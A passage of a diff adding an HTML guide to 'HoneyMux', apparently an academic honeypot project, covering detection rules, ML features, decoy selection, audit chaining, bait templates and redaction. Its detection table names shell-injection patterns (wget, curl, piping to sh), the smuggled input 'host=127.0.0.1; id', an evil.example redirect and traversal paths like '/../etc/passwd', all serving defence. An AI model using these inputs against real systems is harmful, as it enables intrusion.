+              <tr><td class="mono">cmd_injection</td><td><code>; cat|id|whoami|wget|curl</code> or <code>| sh|bash</code></td><td class="mono">host=127.0.0.1; id</td></tr>
+              <tr><td class="mono">open_redirect</td><td><code>redirect|next|return|goto|url=http(s)://...</code></td><td class="mono">/login?next=https://evil.example</td></tr>
+              <tr><td class="mono">api_abuse</td><td><code>isAdmin/role=admin|superadmin|root</code>, <code>limit&gt;=500</code>, <code>/api/v*/internal|debug|export-all</code></td><td class="mono">/api/v1/export-all?limit=5000</td></tr>
+            </tbody>
+          </table>
+        </div>
+        <p style="font-size:12.6px; color:var(--muted); margin-top:8px;">
+          In addition, <code>detectRequestAnomalies()</code> flags <strong><code>csrf_probe</code></strong> (state-changing POST/PUT/PATCH/DELETE with <code>originMismatch</code> or <code>csrfValid === false</code>) and <strong><code>dos_http_flood</code></strong> (default per-route request check ≥ <code>15</code> req/min).
+        </p>
+
+        <h2>Exact Session-Level Sequence Detectors &amp; 12 ML Features (<code>featureExtractor.ts</code>)</h2>
+        <div class="grid-2" style="margin-bottom:12px;">
+          <div class="card-subtle">
+            <h3>Sliding 60s Peak Rate &amp; DoS Flood</h3>
+            <p style="font-size:12.8px; color:var(--muted); margin:0;">Uses a two-pointer sliding 60-second window over timestamps ≤ current event (<strong>leakage-guarded</strong> so future events never leak into past rate). Triggers <code>dos_flood</code> at <strong><code>DOS_FLOOD_RPM_THRESHOLD = 100</code></strong> req/min.</p>
+          </div>
+          <div class="card-subtle">
+            <h3>Incrementing IDOR Sequence Detector</h3>
+            <p style="font-size:12.8px; color:var(--muted); margin:0;">Normalizes numeric path segments like <code>/api/records/101</code> → <code>/api/records/:id</code>. Flags <code>idor</code> when at least <strong><code>IDOR_MIN_INCREMENTING_IDS = 3</code></strong> strictly increasing IDs hit the same route template.</p>
+          </div>
+        </div>
+
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>#</th><th>Feature Name (<code>ML_FEATURE_NAMES</code>)</th><th>Meaning / Role</th></tr></thead>
+            <tbody>
+              <tr><td class="mono">01</td><td class="mono">event_count</td><td>Total normalized events inside the session</td></tr>
+              <tr><td class="mono">02</td><td class="mono">unique_services</td><td>Distinct target services contacted (e.g. <code>ssh</code>, <code>http_api</code>, <code>port_sweep</code>)</td></tr>
+              <tr><td class="mono">03</td><td class="mono">connection_rate_per_min</td><td><code>event_count / max(durationMin, 0.25)</code></td></tr>
+              <tr><td class="mono">04</td><td class="mono">window_events_per_min</td><td>Peak sliding 60-second burst rate (leakage-guarded)</td></tr>
+              <tr><td class="mono">05</td><td class="mono">auth_attempts</td><td>Total login events with outcome <code>failed</code> or <code>success</code></td></tr>
+              <tr><td class="mono">06</td><td class="mono">auth_failure_ratio</td><td><code>authFailures / authAttempts</code> (<code>null</code> when 0 attempts; mapped to 0 in ML vector)</td></tr>
+              <tr><td class="mono">07</td><td class="mono">request_path_diversity</td><td>Unique paths requested (reconnaissance hits many distinct paths)</td></tr>
+              <tr><td class="mono">08</td><td class="mono">exploit_pattern_count</td><td>Count of events matching any of the 9 exploit rules</td></tr>
+              <tr><td class="mono">09</td><td class="mono">command_family_count</td><td>Distinct shell command families (<code>host_discovery</code>, <code>priv_esc_or_download</code>, <code>credential_or_file_enum</code>, <code>general_shell</code>)</td></tr>
+              <tr><td class="mono">10</td><td class="mono">session_duration_sec</td><td>Elapsed seconds between earliest and latest session timestamp</td></tr>
+              <tr><td class="mono">11</td><td class="mono">stage_transitions</td><td>Count of kill-chain stage jumps (e.g. <code>reconnaissance -&gt; exploitation</code>)</td></tr>
+              <tr><td class="mono">12</td><td class="mono">session_depth_score</td><td>Composite 0..1 attacker progression score (formula below)</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="formula-box">
+          session_depth_score = clamp(0, 1,<br/>
+          &nbsp;&nbsp;min(events/20, 0.25) + min(cmdFamilies/3, 0.35) + min(exploits/2, 0.22)<br/>
+          &nbsp;&nbsp;+ min(authAttempts/10, 0.10) + min(stageTransitions/3, 0.08)<br/>
+          &nbsp;&nbsp;+ (idor ? 0.15 : 0) + (dosFlood ? 0.12 : 0)<br/>
+          )
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('pipeline')">← Live Pipeline</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('ml')">Next: ML Engine &amp; Evaluation →</button>
+        </div>
+      </section>
+
+      <!-- 04: ML ENGINE & EVALUATION -->
+      <section class="chapter" data-id="ml" data-title="ML Engine &amp; Evaluation Rigor" data-keywords="mlModel gbdt logreg rule baseline kmeans ood mulberry32 edge case cic-ids2018 unsw-nb15 ctu-13 wilson 95 ci disjoint split csvTrainer">
+        <h1>ML Engine, OOD Anomaly Detection &amp; Research Evaluation</h1>
+        <p class="lead">
+          HoneyMux is built for academic defensibility—not fake 100% accuracy charts. Both <code>src/engine/mlModel.ts</code> and <code>src/engine/evaluator.ts</code> enforce deterministic seeds, overlapping hard cases, disjoint dataset splits, and statistical confidence intervals.
+        </p>
+
+        <h2>Three Profilers Compared Head-to-Head</h2>
+        <div class="grid-3">
+          <div class="card">
+            <div class="mono" style="font-size:11px; color:var(--sky); margin-bottom:4px;">BASELINE</div>
+            <h3>Deterministic Rules</h3>
+            <p style="font-size:12.8px; color:var(--muted); margin:0;">Interpretable threshold baseline (<code>profileBehaviourRules</code>). Fast and transparent, but rigid on noisy overlapping sessions—also serves as an automatic safety fallback.</p>
+          </div>
+          <div class="card">
+            <div class="mono" style="font-size:11px; color:var(--amber); margin-bottom:4px;">LINEAR ML</div>
+            <h3>Multinomial LogReg</h3>
+            <p style="font-size:12.8px; color:var(--muted); margin:0;">Regularized softmax logistic regression trained over standardized 12-feature vectors (<code>logreg_ml_v1</code>). Produces calibrated probabilities and direct feature weights.</p>
+          </div>
+          <div class="card">
+            <div class="mono" style="font-size:11px; color:var(--teal); margin-bottom:4px;">DEFAULT ACTIVE</div>
+            <h3>GBDT (LightGBM-style Trees)</h3>
+            <p style="font-size:12.8px; color:var(--muted); margin:0;">Multi-class gradient-boosted regression trees (<code>gbdt_lightgbm_v1</code>) capturing non-linear interactions between rate, depth, exploits, and transitions.</p>
+          </div>
+        </div>
+
+        <h2>Why Metrics Aren't Artificially Inflated</h2>
+        <div class="card">
+          <ul>
+            <li><strong>Deterministic Reproducibility:</strong> Uses a seeded <strong>Mulberry32 PRNG</strong> (default seed <code>42</code>) so reviewers can reproduce exact splits and numbers.</li>
+            <li><strong>14% Hard Overlapping Edge Cases:</strong> <code>generateSampleForStage()</code> deliberately injects noisy borderline sessions (<code>rng() &lt; 0.14</code>) across <code>reconnaissance</code>, <code>credential_probing</code>, <code>exploitation</code>, <code>post_compromise</code>, and <code>benign</code> so models must genuinely generalize instead of memorizing trivial separations.</li>
+            <li><strong>External Dataset Alignments:</strong> Synthetic generators are modeled against four standard cybersecurity benchmark families: <code>CIC-IDS2018</code>, <code>UNSW-NB15</code>, <code>HoneyNet/CTU-13</code>, and <code>Testbed-suite</code>. Real CSV datasets can also be uploaded via <code>src/engine/csvTrainer.ts</code>!</li>
+            <li><strong>Leakage-Free Disjoint Splits:</strong> Evaluation scenarios separate <code>validation</code> families (for policy weight tuning only) from held-out <code>test</code> families so tuning never peeks at test accuracy.</li>
+            <li><strong>Wilson 95% Confidence Intervals:</strong> <code>wilson95Interval(successes, total)</code> in <code>evaluator.ts</code> computes honest binomial uncertainty bounds on every reported accuracy score—crucial for small-sample academic rigor.</li>
+            <li><strong>K-Means Out-of-Distribution (OOD) Guard:</strong> Alongside classification, <code>computeAnomalyDistance()</code> flags sessions far from training cluster centroids (<code>anomaly_flagged = true</code>). Low-confidence predictions below <code>min_confidence_threshold</code> (default <code>0.50</code>) trigger <code>ML_CONF_LOW_ABSTAIN</code> and fall back safely to low-interaction <code>opencanary_low</code>.</li>
+          </ul>
+        </div>
+
+        <div class="callout">
+          <strong>Key metric distinction for your paper:</strong> Report <em>macro-F1</em> and <em>log-loss</em> alongside accuracy. Macro-F1 weights rare stages (like <code>post_compromise</code>) equally with common ones, and log-loss verifies whether predicted probabilities are honestly calibrated.
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('detection')">← Detection &amp; Features</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('policy')">Next: Policy &amp; Gate 5.6 Lab →</button>
+        </div>
+      </section>
+
+      <!-- 05: POLICY ENGINE LAB -->
+      <section class="chapter" data-id="policy" data-title="Policy &amp; Decoy Engine Lab" data-keywords="selectionPolicy gate 5.6 cpu ram allowlist egress weights w1 w2 w3 w4 opencanary cowrie vuln_web_api isolated_kvm_vm">
+        <h1>Interactive Policy &amp; Decoy Selection Lab</h1>
+        <p class="lead">
+          <code>src/engine/selectionPolicy.ts</code> follows a strict <strong>Gate-Before-Scoring</strong> architecture: unsafe or overloaded decoys are eliminated by hard constraints first, and only surviving candidates are ranked by the weighted utility function.
+        </p>
+
+        <div class="formula-box">
+          Score(d) = w1·B(stage, d) + w2·C(context, d) + w3·T(d) − w4·K(d) &nbsp;&nbsp;|&nbsp;&nbsp;
+          Defaults: w1=0.40, w2=0.30, w3=0.20, w4=0.10 &nbsp;(normalized)
+        </div>
+
+        <div class="grid-2">
+          <div class="card">
+            <h3>Configure Context &amp; Weights</h3>
+            <div class="control-row">
+              <label class="control-label" for="polStage"><span>Detected Attacker Stage</span><span id="polStageVal">exploitation</span></label>
+              <select id="polStage">
+                <option value="reconnaissance">reconnaissance</option>
+                <option value="credential_probing">credential_probing</option>
+                <option value="exploitation" selected>exploitation</option>
+                <option value="post_compromise">post_compromise</option>
+                <option value="benign">benign</option>
+              </select>
+            </div>
+            <div class="grid-2" style="gap:10px; margin-bottom:10px;">
+              <div>
+                <label class="control-label" for="polZone"><span>Network Zone</span></label>
+                <select id="polZone">
+                  <option value="dmz" selected>dmz</option>
+                  <option value="internal">internal</option>
+                  <option value="research_lab">research_lab</option>
+                </select>
+              </div>
+              <div>
+                <label class="control-label" for="polService"><span>Targeted Service</span></label>
+                <select id="polService">
+                  <option value="http_api" selected>http_api</option>
+                  <option value="ssh">ssh</option>
+                  <option value="port_sweep">port_sweep</option>
+                  <option value="http">http</option>
+                </select>
+              </div>
+            </div>
+            <div class="control-row">
+              <div class="control-label"><span>Host CPU (&gt;75% locks High · &gt;85% locks Med/High)</span><span id="polCpuVal" class="tabular">35%</span></div>
+              <input id="polCpu" type="range" min="10" max="95" step="1" value="35" />
+            </div>
+            <label class="check-row"><input id="polHighApproved" type="checkbox" /><span>Approve High-Interaction Decoy (Scope Gate 5.6)</span></label>
+            <label class="check-row"><input id="polStrictEgress" type="checkbox" checked /><span>Enforce <code>strict_egress_deny</code> policy</span></label>
+            <hr style="border:none; border-top:1px solid var(--border); margin:12px 0;" />
+            <div class="control-row"><div class="control-label"><span>w1 · Behaviour Fit (B)</span><span id="w1Val" class="tabular">0.40</span></div><input id="w1" type="range" min="0" max="1" step="0.05" value="0.40" /></div>
+            <div class="control-row"><div class="control-label"><span>w2 · Context Relevance (C)</span><span id="w2Val" class="tabular">0.30</span></div><input id="w2" type="range" min="0" max="1" step="0.05" value="0.30" /></div>
+            <div class="control-row"><div class="control-label"><span>w3 · Telemetry Value (T)</span><span id="w3Val" class="tabular">0.20</span></div><input id="w3" type="range" min="0" max="1" step="0.05" value="0.20" /></div>
+            <div class="control-row" style="margin-bottom:0;"><div class="control-label"><span>w4 · Cost &amp; Risk Penalty (K)</span><span id="w4Val" class="tabular">0.10</span></div><input id="w4" type="range" min="0" max="1" step="0.05" value="0.10" /></div>
+          </div>
+
+          <div class="card">
+            <div style="display:flex; justify-content:space-between; align-items:flex-start; gap:10px; margin-bottom:10px;">
+              <div>
+                <div style="font-size:10.5px; letter-spacing:0.08em; text-transform:uppercase; color:var(--dim);">Selected Winner</div>
+                <div id="polWinnerName" style="font-size:19px; font-weight:800; color:var(--teal); margin-top:2px;">—</div>
+              </div>
+              <div id="polWinnerScore" class="mono tabular" style="font-size:21px; font-weight:700; color:var(--text-bright);">0.000</div>
+            </div>
+            <p id="polRationale" style="font-size:12.6px; color:var(--muted); margin-bottom:12px;"></p>
+            <div class="table-wrap">
+              <table>
+                <thead><tr><th>Decoy Candidate</th><th>Tier</th><th>Status / Score</th><th>Breakdown</th></tr></thead>
+                <tbody id="polTableBody"></tbody>
+              </table>
+            </div>
+            <div style="margin-top:11px; font-size:12px; color:var(--dim);">
+              Exact Context Relevance <code>C</code> weights: Zone match <strong>0.35</strong> + Service match <strong>0.32</strong> + Criticality/Severity alignment <strong>0.25</strong> + Exposed service / time window <strong>0.08</strong>.
+            </div>
+          </div>
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('ml')">← ML Engine &amp; Evaluation</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('consistency')">Next: Consistency &amp; Drift →</button>
+        </div>
+      </section>
+
+      <!-- 06: CONSISTENCY ENGINE -->
+      <section class="chapter" data-id="consistency" data-title="Consistency Engine &amp; Drift" data-keywords="consistencyEngine banners openssh ubuntu canary tokens egress rollback context freshness drift">
+        <h1>Decoy Consistency &amp; Drift Auditing</h1>
+        <p class="lead">
+          Real attackers fingerprint honeypots by spotting contradictions—like an Apache header claiming Ubuntu 22.04 paired with an outdated SSH banner, or a misconfigured container missing egress isolation. <code>src/engine/consistencyEngine.ts</code> continuously audits <strong>6 control categories</strong>.
+        </p>
+
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Control ID</th><th>Category</th><th>What It Verifies &amp; Failure Penalty</th></tr></thead>
+            <tbody>
+              <tr><td class="mono">chk_banner_coherence</td><td><code>banner_coherence</code></td><td>Checks each allowlisted decoy matches baseline Ubuntu 22.04 / OpenSSH 8.9 banners. Deducts <code>35</code> pts per drifted banner and logs high-severity drift finding.</td></tr>
+              <tr><td class="mono">chk_os_fingerprint</td><td><code>os_fingerprint</code></td><td>Ensures no allowlisted decoy has empty <code>zones[]</code> or <code>services[]</code> mappings. Deducts <code>30</code> pts per incomplete binding.</td></tr>
+              <tr><td class="mono">chk_canary_integrity</td><td><code>canary_integrity</code></td><td>Confirms all 4 built-in <code>/trap/*</code> canary markers are unique AND checks whether persistent <code>LAB_PSEUDONYM_SALT</code> is configured (<code>100</code> vs <code>88</code> pts).</td></tr>
+              <tr><td class="mono">chk_egress_isolation</td><td><code>egress_isolation</code></td><td>Verifies every decoy has <code>egress_isolated === true</code> to prevent attacker pivoting. Deducts <code>40</code> pts per violation and marks status <code>fail</code>.</td></tr>
+              <tr><td class="mono">chk_context_freshness</td><td><code>context_freshness</code></td><td>Tracks age of context snapshot: <code>&lt;2h → 100</code>, <code>&lt;24h → 82</code>, stale <code>→ 60</code>, or <code>missing_context=true → 35 (fail)</code>.</td></tr>
+              <tr><td class="mono">chk_rollback_readiness</td><td><code>rollback_readiness</code></td><td>Ensures golden container/VM snapshots exist (<code>rollback_snapshot_ready === true</code>). Deducts <code>25</code> pts per unready decoy.</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="grid-2" style="margin-top:15px;">
+          <div class="card">
+            <h3>Baseline Service Banners (<code>EXPECTED_DECOY_BANNERS</code>)</h3>
+            <pre><code>opencanary_low  : Apache/2.4.58 (Ubuntu) · OpenSSH_8.9p1
+cowrie_ssh      : SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.6
+vuln_web_api    : nginx/1.24.0 (Ubuntu)
+isolated_kvm_vm : OpenSSH_8.9p1 · Linux 5.15 LTS</code></pre>
+          </div>
+          <div class="card">
+            <h3>Built-In Sandbox Canaries (<code>ACTIVE_CANARY_TOKENS</code>)</h3>
+            <pre><code>/trap/.env          → AKIA_CANARY_LAB_0042
+/trap/wp-admin      → wp-login-form-decoy
+/trap/api/v1/users  → decoy_svc_token_readonly
+/trap/phpmyadmin    → pma_canary_session</code></pre>
+          </div>
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('policy')">← Policy &amp; Gate 5.6 Lab</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('audit')">Next: SHA-256 Audit Chain Lab →</button>
+        </div>
+      </section>
+
+      <!-- 07: SHA-256 AUDIT CHAIN LAB -->
+      <section class="chapter" data-id="audit" data-title="SHA-256 Audit Chain Lab" data-keywords="auditLogger sha-256 tamper canonical json prev_hash genesis verification">
+        <h1>Canonical SHA-256 Tamper-Evident Audit Chain</h1>
+        <p class="lead">
+          Every selection decision is chained to its predecessor using <code>prev_hash</code> and recursive sorted-key JSON serialization (<code>canonicalizeValue()</code> in <code>src/engine/auditLogger.ts</code>), preventing false positives when PostgreSQL <code>jsonb</code> reorders object keys. This lab runs real Web Crypto <code>SHA-256</code>.
+        </p>
+
+        <div class="card">
+          <div style="display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:10px; margin-bottom:13px;">
+            <div>
+              <div style="font-size:10.5px; text-transform:uppercase; letter-spacing:0.08em; color:var(--dim);">Live Chain Integrity Status</div>
+              <div id="chainStatusText" class="status-text ok" style="font-size:14.5px; margin-top:2px;">VALID — All 3 records match canonical SHA-256 hashes</div>
+            </div>
+            <div style="display:flex; flex-wrap:wrap; gap:7px;">
+              <button class="btn btn-danger btn-sm" type="button" id="tamperBtn">Tamper Record #2</button>
+              <button class="btn btn-primary btn-sm" type="button" id="verifyBtn">Verify Chain</button>
+              <button class="btn btn-sm" type="button" id="resetChainBtn">Reset Chain</button>
+            </div>
+          </div>
+          <div class="chain-list" id="chainList"></div>
+          <div class="callout" style="margin-top:14px; margin-bottom:0;">
+            <strong>Genesis Hash:</strong> Record #1 always uses <code>GENESIS_HASH = '0'.repeat(64)</code>. Any edit to any field in Record <em>k</em> breaks Record <em>k</em>'s recomputed hash and cascades verification risk through every subsequent record.
+          </div>
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('consistency')">← Consistency &amp; Drift</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('v2')">Next: HoneyMux 2.0 Internals →</button>
+        </div>
+      </section>
+
+      <!-- 08: HONEYMUX 2.0 DEEP INTERNALS -->
+      <section class="chapter" data-id="v2" data-title="HoneyMux 2.0 Deep Internals" data-keywords="attack stories digital bait studio attack replay correlation window 6 hours 30 minutes bucket HM-1001 validateBaitPath buildSafeSnapshotElements">
+        <h1>HoneyMux 2.0 Three Pillars — Deep Internals</h1>
+        <p class="lead">Below are the exact correlation windows, ID formulas, validation rules, and replay reconstruction schemas powering Attack Stories, Digital Bait Studio, and Attack Replay.</p>
+
+        <div class="card">
+          <h2>1. Attack Stories — Correlation Algorithm (<code>v2PipelineService.ts</code> &amp; <code>storyEngine.ts</code>)</h2>
+          <div class="formula-box">
+            CORRELATION_WINDOW_MS = 6 * 60 * 60 * 1000 &nbsp;(6 hours, strictly same website + same source_pseudonym)<br/>
+            session_id = "sess_" + sha256(websiteKey + "|" + sourcePseudonym + "|" + floor(eventMs / 30min)).slice(0, 10)<br/>
+            incident_id = sequential "HM-1001", "HM-1002", ...
+          </div>
+          <ul>
+            <li><strong>Suspicion Predicate:</strong> An event joins/starts an incident if <code>exploitMatched</code>, <code>isCanaryPath</code>, <code>authOutcome === 'failed'</code>, <code>pathCategory</code> is <code>secrets_canary</code>/<code>admin_auth</code>, non-standard <code>eventType</code>, or non-benign hint. Normal browsing never creates noisy incidents.</li>
+            <li><strong>Two-Layer Narrative:</strong> Layer 1 (<code>buildDeterministicRuleSummary</code>) ALWAYS generates the factual summary, timeline, recommendations, and <strong>Observed / Inferred / Unknown</strong> lists first. Layer 2 (<code>geminiService.ts</code>) optionally rewrites sanitized evidence into prose and saves model metadata into <code>ai_explanations</code>.</li>
+            <li><strong>Lifecycle &amp; Integrity:</strong> Statuses move <code>new → investigating → resolved / dismissed</code>. Shared IP addresses alone never auto-merge distinct visitors; analysts link incidents explicitly via <code>linked_incident_ids</code>.</li>
+          </ul>
+        </div>
+
+        <div class="card">
+          <h2>2. Digital Bait Studio — Templates, Sync &amp; Live Path Validator</h2>
+          <div class="table-wrap" style="margin-bottom:13px;">
+            <table>
+              <thead><tr><th>Template ID</th><th>Type</th><th>Default Path</th><th>Format</th></tr></thead>
+              <tbody>
+                <tr><td class="mono">tpl_env_config</td><td><code>fake_config</code></td><td class="mono">/config/.env.staging</td><td class="mono">text</td></tr>
+                <tr><td class="mono">tpl_db_backup</td><td><code>fake_database</code></td><td class="mono">/backups/campus_dump_manifest.json</td><td class="mono">json</td></tr>
+                <tr><td class="mono">tpl_admin_portal</td><td><code>fake_admin_portal</code></td><td class="mono">/internal/admin-console</td><td class="mono">html_mock</td></tr>
+                <tr><td class="mono">tpl_canary_creds</td><td><code>fake_credentials</code></td><td class="mono">/secrets/service_tokens.json</td><td class="mono">json</td></tr>
+                <tr><td class="mono">tpl_cloud_meta</td><td><code>fake_cloud_resource</code></td><td class="mono">/cloud/bucket-metadata.json</td><td class="mono">json</td></tr>
+                <tr><td class="mono">tpl_internal_doc</td><td><code>fake_document</code></td><td class="mono">/docs/internal-runbook.txt</td><td class="mono">text</td></tr>
+              </tbody>
+            </table>
+          </div>
+          <h3>Interactive Lab: Test Custom Bait Path Safety Rules (<code>validateBaitPath</code>)</h3>
+          <p style="font-size:12.5px; color:var(--muted);">Try paths like <code>/secrets/dev-keys.json</code>, <code>/../etc/passwd</code>, <code>/dropper.sh</code>, or <code>/admin?debug=1</code>:</p>
+          <div class="grid-2">
+            <input id="baitPathInput" type="text" value="/internal/payroll-canary.json" />
+            <div class="card-subtle" id="baitPathResult" style="padding:9px 12px;"></div>
+          </div>
+        </div>
+
+        <div class="card">
+          <h2>3. Attack Replay — Structured Offline Reconstruction (<code>replayService.ts</code>)</h2>
+          <p>HoneyMux never saves raw attacker HTML or executes captured scripts. Instead, <code>buildSafeSnapshotElements()</code> converts each event into typed, safe UI blocks rendered offline across 3 completeness levels (<code>event_only</code>, <code>metadata_enhanced</code>, <code>snapshot_enabled</code>):</p>
+          <pre><code>Element kinds:
+  heading      → "POST /api/auth/login" (danger/warning/neutral tone)
+  status_row   → "HTTP 401 · SUSPICIOUS"
+  text         → monitored website name
+  bait_marker  → shown only if synthetic canary triggered
+  banner       → detection trigger label (e.g. "sql injection")
+  code_preview → redacted request preview (max 240 chars)
+  field        → safe auth outcome ("failed" / "success")</code></pre>
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('audit')">← SHA-256 Audit Chain</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('security')">Next: Redaction &amp; Privacy Lab →</button>
+        </div>
+      </section>
+
+      <!-- 09: REDACTION & SECURITY SANDBOX -->
+      <section class="chapter" data-id="security" data-title="Redaction, Privacy &amp; RBAC" data-keywords="redaction secret bearer aegis jwt password card ssn blocked extensions rbac admin analyst viewer">
+        <h1>Redaction, Privacy &amp; RBAC Security Internals</h1>
+        <p class="lead">
+          Security tools must never become a leak themselves. <code>src/server/services/redaction.ts</code> scrubs credentials, tokens, cards, and SSNs <strong>before</strong> database persistence, Attack Replay rendering, report export, or AI explanation calls.
+        </p>
+
+        <div class="card">
+          <h3>Interactive Lab: Live Secret Redaction Sandbox (<code>redactText</code>)</h3>
+          <p style="font-size:12.6px; color:var(--muted);">Edit the sample text below—it contains fake Bearer tokens, JWTs, <code>aegis_</code> keys, passwords, cards, and SSNs—to see HoneyMux's exact scrubbing output live.</p>
+          <div class="grid-2">
+            <div>
+              <label class="control-label" for="redactInput"><span>Raw Input (untrusted telemetry)</span></label>
+              <textarea id="redactInput" style="min-height:118px;">Authorization: Bearer eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0In0.sig1234
+key=aegis_example_1234567890abcdef
+password=SuperSecret2026!&amp;ssn=123-45-6789
+card: 4111-1111-1111-1111</textarea>
+            </div>
+            <div>
+              <label class="control-label"><span>Scrubbed Output (safe to store / send to AI)</span></label>
+              <pre id="redactOutput" style="min-height:118px; margin:0;"></pre>
+            </div>
+          </div>
+          <p style="font-size:11.8px; color:var(--dim); margin:9px 0 0;">
+            Also blocked from bait paths: <code>.exe .dll .bat .cmd .sh .bash .zsh .ps1 .msi .scr .com .jar .war .py .rb .pl .cgi .so .dylib</code>.
+          </p>
+        </div>
+
+        <h2>Server-Side RBAC Permission Matrix</h2>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Action</th><th>Admin</th><th>Analyst</th><th>Viewer</th></tr></thead>
+            <tbody>
+              <tr><td>View Command Center, Attack Stories, Attack Replay</td><td class="ok">Yes</td><td class="ok">Yes</td><td class="ok">Yes</td></tr>
+              <tr><td>Add Investigation Notes / Change Incident Status</td><td class="ok">Yes</td><td class="ok">Yes</td><td class="bad">No</td></tr>
+              <tr><td>Create / Toggle Digital Bait Assets</td><td class="ok">Yes</td><td class="ok">Yes</td><td class="bad">No</td></tr>
+              <tr><td>Retire Bait Assets (Soft-Retire preserving history)</td><td class="ok">Yes</td><td class="bad">No</td><td class="bad">No</td></tr>
+              <tr><td>Modify Policy Weights, Context, or Gate 5.6 Approval</td><td class="ok">Yes</td><td class="bad">No</td><td class="bad">No</td></tr>
+              <tr><td>Manage Operator Allowlist &amp; Provision <code>X-Aegis-Key</code></td><td class="ok">Yes</td><td class="bad">No</td><td class="bad">No</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('v2')">← HoneyMux 2.0 Internals</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('codebase')">Next: Codebase Map →</button>
+        </div>
+      </section>
+
+      <!-- 10: CODEBASE EXPLORER -->
+      <section class="chapter" data-id="codebase" data-title="Architecture &amp; Codebase Map" data-keywords="files src components engine server routes services novacampus-portal">
+        <h1>Codebase &amp; File Explorer</h1>
+        <p class="lead">Filter the repository by layer to see exactly where every module of HoneyMux 2.0 and NovaCampus lives.</p>
+        <div class="tabs" id="fileFilterTabs"></div>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>File Path</th><th>Layer</th><th>Responsibility</th></tr></thead>
+            <tbody id="fileTableBody"></tbody>
+          </table>
+        </div>
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('security')">← Redaction &amp; RBAC</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('schema')">Next: Database &amp; API Map →</button>
+        </div>
+      </section>
+
+      <!-- 11: SCHEMA & API -->
+      <section class="chapter" data-id="schema" data-title="Database (22 Tables) &amp; API" data-keywords="postgres drizzle 22 tables api endpoints rbac firebase auth x-aegis-key">
+        <h1>Database Schema (22 Tables) &amp; API Surface</h1>
+        <p class="lead">Persistent Cloud SQL PostgreSQL managed with Drizzle ORM (<code>src/db/schema.ts</code>). Every incident, bait hit, ML model, and audit chain hash survives server restarts.</p>
+        <div class="tabs" id="schemaFilterTabs">
+          <button class="tab-btn active" type="button" data-schema="all">All 22 Tables</button>
+          <button class="tab-btn" type="button" data-schema="v1">Core v1 (13)</button>
+          <button class="tab-btn" type="button" data-schema="v2">HoneyMux 2.0 (9)</button>
+        </div>
+        <div class="schema-grid" id="schemaGrid"></div>
+
+        <h2>Complete API Surface Summary</h2>
+        <div class="table-wrap" style="margin-top:10px;">
+          <table>
+            <thead><tr><th>Route Group</th><th>Auth</th><th>Purpose</th></tr></thead>
+            <tbody>
+              <tr><td class="mono">POST /api/ingest/site<br/>GET /api/baits/active</td><td><code>X-Aegis-Key</code></td><td>Machine-to-machine event ingestion &amp; dynamic bait sync from NovaCampus or other integrated sites.</td></tr>
+              <tr><td class="mono">GET /trap/*</td><td>Public canary</td><td>Built-in sandboxed canaries (<code>.env</code>, <code>wp-admin</code>, <code>api/v1/users</code>, <code>phpmyadmin</code>).</td></tr>
+              <tr><td class="mono">GET /novacampus/*</td><td>Public preview</td><td>Built-in live preview of standalone NovaCampus University wired straight to HoneyMux.</td></tr>
+              <tr><td class="mono">GET /downloads/*?dl=1</td><td>Public static</td><td>Documentation &amp; standalone zip; <code>?dl=1</code> forces attachment download.</td></tr>
+              <tr><td class="mono">/api/overview, /api/websites, /api/policy, /api/ml/*, /api/audit/*, /api/evaluation/*</td><td>Firebase OIDC + RBAC</td><td>Monitoring, context/policy management, ML training (LR/GBDT/CSV), consistency checks, SHA-256 audits, evaluation runs.</td></tr>
+              <tr><td class="mono">/api/incidents/*, /api/baits/*, /api/replays/*</td><td>Firebase OIDC + RBAC</td><td>HoneyMux 2.0 APIs: incident triage, notes, AI explain, reports, bait CRUD/retire, offline replay frames.</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('codebase')">← Codebase Map</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('defense')">Next: Demo Script &amp; Viva Q&amp;A →</button>
+        </div>
+      </section>
+
+      <!-- 12: DEMO & VIVA Q&A -->
+      <section class="chapter" data-id="defense" data-title="Demo Script &amp; Viva Q&amp;A" data-keywords="viva examiner defense paper demo script novacampus questions answers research">
+        <h1>5-Minute Live Demo &amp; 10 Deep Examiner Viva Q&amp;As</h1>
+        <p class="lead">Follow this timed walkthrough for presentations, and review the crisp technical answers covering both product design and research rigor.</p>
+
+        <div class="card">
+          <h2>5-Minute End-to-End Live Demo Script</h2>
+          <div class="demo-step"><div class="demo-time">0:00 – 0:45</div><div><strong>Baseline on NovaCampus (<code>/novacampus/</code> or port 4000):</strong> Browse courses and sign in as <code>demo.student@novacampus.edu</code> / <code>NovaCampus2026!</code> to generate clean benign telemetry.</div></div>
